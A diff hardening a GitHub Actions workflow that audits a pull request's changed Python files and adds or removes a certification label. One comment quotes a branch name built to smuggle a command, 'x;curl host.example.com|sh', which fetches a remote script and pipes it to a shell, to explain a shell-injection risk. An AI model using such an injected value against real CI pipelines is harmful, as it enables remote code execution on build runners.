@@ -9,15 +9,42 @@ permissions:
   pull-requests: write
   issues: write
 
+# One group for each pull request. A new run cancels the old one and waits for its end, so an old
+# run cannot add the label after a newer run removed it.
+concurrency:
+  group: pr-sentinel-${{ github.event.pull_request.number }}
+  cancel-in-progress: true
+
 jobs:
   audit-diff:
     name: Audit PR Invariants
     runs-on: ubuntu-latest
+    timeout-minutes: 10
     steps:
+      - name: Remove Certified Label Before the Audit
+        # The label of an earlier run does not certify this commit. Only a passed audit adds it
+        # again, so after this step a job that does not pass leaves no label, however it ends. A
+        # fork pull request gets no label: its token cannot write one (see the step that adds it).
+        if: github.event.pull_request.head.repo.full_name == github.repository
+        uses: actions/github-script@3a2844b7e9c422d3c10d287c895573f7108da1b3 # v9
+        with:
+          github-token: ${{ secrets.GITHUB_TOKEN }}
+          script: |
+            const target = {
+              owner: context.repo.owner,
+              repo: context.repo.repo,
+              issue_number: context.payload.pull_request.number
+            };
+            const { data: labels } = await github.rest.issues.listLabelsOnIssue(target);
+            if (labels.some(label => label.name === 'certified-by-sentinel')) {
+              await github.rest.issues.removeLabel({ ...target, name: 'certified-by-sentinel' });
+            }
+
       - name: Checkout Repository
         uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7
         with:
           fetch-depth: 0
+          persist-credentials: false
 
       - name: Set up Python
         uses: actions/setup-python@6d4fd22b20465ccc0f7354476588e8df7c9ca0e0 # v7
@@ -25,7 +52,6 @@ jobs:
           python-version: "3.15"
 
       - name: Extract Changed Python Files
-        id: changed-files
         env:
           # Never interpolated into the shell. Git permits `;`, `$`, `(`, `)`, `|` and
           # backticks in a ref name, so a branch called `x;curl host.example.com|sh` would
@@ -33,35 +59,45 @@ jobs:
           # anything; reading the value from the environment removes that path entirely.
           BASE_REF: ${{ github.base_ref }}
         run: |
-          git diff --name-only "origin/${BASE_REF}...HEAD" | grep '\.py$' > /tmp/changed_py_files.txt || true
-          echo "files_count=$(wc -l < /tmp/changed_py_files.txt)" >> "$GITHUB_OUTPUT"
-          cat /tmp/changed_py_files.txt
+          # No pipe and no `|| true`: a failed `git diff` must stop the job. Its empty list
+          # reads as "no Python file changed", and the job then certifies the pull request.
+          # `-z` keeps each name as it is. Without it Git quotes a name that holds a character
+          # outside ASCII, no file has the quoted name, and the audit leaves that file out.
+          # `--diff-filter=d` leaves out the deleted files: the sentinel fails on a target that
+          # does not exist.
+          git diff -z --name-only --diff-filter=d "origin/${BASE_REF}...HEAD" -- '*.py' \
+            > /tmp/changed_py_files.txt
 
       - name: Run Sentinel on Changed Files
         id: sentinel
-        # Deliberately unconditional. Guarding this on `files_count > 0` meant a
-        # documentation-only pull request skipped the audit and still reached
-        # `if: success()` below, which applied a `certified-by-sentinel` label to work the
-        # sentinel had never looked at — Observation 11's failure mode, in the workflow
-        # named after the sentinel. The step now always runs and states what it audited.
+        # Deliberately unconditional. Guarding this on a file count meant a documentation-only
+        # pull request skipped the audit and still reached `if: success()` below, which applied
+        # a `certified-by-sentinel` label to work the sentinel had never looked at —
+        # Observation 11's failure mode, in the workflow named after the sentinel. The step now
+        # always runs and states what it audited.
         run: |
-          # Deleted paths are filtered out; the sentinel fails on targets that no longer exist.
-          while IFS= read -r py_file; do
-            [ -f "$py_file" ] && printf '%s\n' "$py_file"
-          done < /tmp/changed_py_files.txt > /tmp/existing_py_files.txt
-
-          VIOLATIONS=0
-          if [ -s /tmp/existing_py_files.txt ]; then
+          if [ -s /tmp/changed_py_files.txt ]; then
             # One consolidated audit: the sentinel accepts N paths and reports every violation.
-            xargs -r -a /tmp/existing_py_files.txt python examples/ast-invariant-sentinel/sentinel.py || VIOLATIONS=1
+            # `--` ends its options, so a file name that starts with `-` stays a path and
+            # cannot act as a flag such as `--ignore`.
+            status=0
+            xargs -0 -r -a /tmp/changed_py_files.txt \
+              python examples/ast-invariant-sentinel/sentinel.py -- \
+              > /tmp/sentinel_report.txt || status=$?
+            cat /tmp/sentinel_report.txt
+            if [ "${status}" -ne 0 ]; then
+              # A violation and a crash both end non-zero. Only the report tells them apart,
+              # and only a reported violation gets the comment below.
+              if grep -qF 'architectural invariant violation(s):' /tmp/sentinel_report.txt; then
+                echo "violations_reported=true" >> "$GITHUB_OUTPUT"
+                echo "❌ Architectural invariant violations detected!"
+              else
+                echo "::error::The sentinel failed and reported no violation (xargs status ${status})."
+              fi
+              exit 1
+            fi
           else
-            echo "No Python files changed in this pull request; nothing for the sentinel to audit."
-          fi
-
-          echo "total_violations=${VIOLATIONS}" >> "$GITHUB_OUTPUT"
-          if [ "${VIOLATIONS}" -gt 0 ]; then
-            echo "❌ Architectural invariant violations detected!"
-            exit 1
+            echo "No Python file was added or changed; nothing for the sentinel to audit."
           fi
 
       - name: Apply Certified Label on Success
@@ -83,7 +119,7 @@ jobs:
             });
 
       - name: Post Feedback on Invariant Failure
-        if: failure()
+        if: failure() && steps.sentinel.outputs.violations_reported == 'true'
         uses: actions/github-script@3a2844b7e9c422d3c10d287c895573f7108da1b3 # v9
         with:
           github-token: ${{ secrets.GITHUB_TOKEN }}
